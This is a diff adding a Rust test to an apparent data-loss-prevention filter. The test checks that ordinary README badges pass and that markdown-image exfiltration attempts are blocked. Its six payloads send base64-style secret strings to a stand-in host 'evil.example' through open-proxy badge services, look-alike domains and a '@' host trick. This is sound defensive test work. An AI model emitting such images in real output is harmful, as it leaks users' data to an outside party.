@@ -341,6 +341,39 @@ fn exfil_with_data_blocks_in_prose_only() {
     );
 }
 
+/// R5: README badges from static badge services pass whatever their URL
+/// carries (a codecov graph token, a branch, a template placeholder), even
+/// with the 0.1.0 fail-closed settings; a badge URL that makes the service
+/// fetch another URL (an open proxy) and look-alike hosts are judged like
+/// any host.
+#[test]
+fn static_badges_pass_open_proxies_do_not() {
+    let readme = "# myproj\n[![CI](https://github.com/acme/myproj/actions/workflows/ci.yml/badge.svg?branch=feature/ABC-1234-fix)](https://github.com/acme/myproj/actions)\n[![codecov](https://codecov.io/gh/acme/myproj/branch/main/graph/badge.svg?token=AB12CD34EF)](https://codecov.io/gh/acme/myproj)\n![license](https://img.shields.io/badge/license-MIT-blue.svg?style=flat-square&logo=data:image/svg%2bxml;base64,PHN2ZyB4bWxucz0iaHR0cDovL3d3dy53My5vcmcvMjAwMC9zdmciLz4)\n![build](https://img.shields.io/badge/{name}-passing-green)\n![cov](https://coveralls.io/repos/github/acme/myproj/badge.svg?branch=s3cr3tBranch9)";
+    let strict = "markdown_exfil: { action: block, links: block, autoload_without_data: block }";
+    for yaml in ["{}", EXAMPLE, strict] {
+        let f = factory(yaml);
+        let r = assert_untouched(&f, &ctx(None, None), readme);
+        assert!(
+            r.findings
+                .iter()
+                .all(|f| !f.rule_id.starts_with("dlp.exfil")),
+            "{yaml}: {:?}",
+            rules(&r)
+        );
+    }
+    let f = factory(EXAMPLE);
+    for s in [
+        "![x](https://img.shields.io/endpoint?url=https://evil.example/c2VjcmV0LWRhdGEtaGVyZQ.json)",
+        "![x](https://img.shields.io/badge/dynamic/json?url=https%3A%2F%2Fevil.example%2Fs3cr3tV4lue&query=a)",
+        "![x](https://badgen.net/https/evil.example/c2VjcmV0LWRhdGEtaGVyZQ)",
+        "![x](https://github.com/evil/repo/raw/main/c2VjcmV0LWRhdGEtaGVyZQ.png)",
+        "![x](https://img.shields.io.evil.example/badge/c2VjcmV0LWRhdGEtaGVyZQ.svg)",
+        "![x](https://img.shields.io@evil.example/c2VjcmV0LWRhdGEtaGVyZQ.svg)",
+    ] {
+        assert!(run_all(&f, &ctx(None, None), s).blocked, "not blocked: {s}");
+    }
+}
+
 #[test]
 fn canary_acts_inside_code_and_tool_arguments() {
     let dir = std::env::temp_dir().join(format!("shield-dlp-code-canary-{}", std::process::id()));
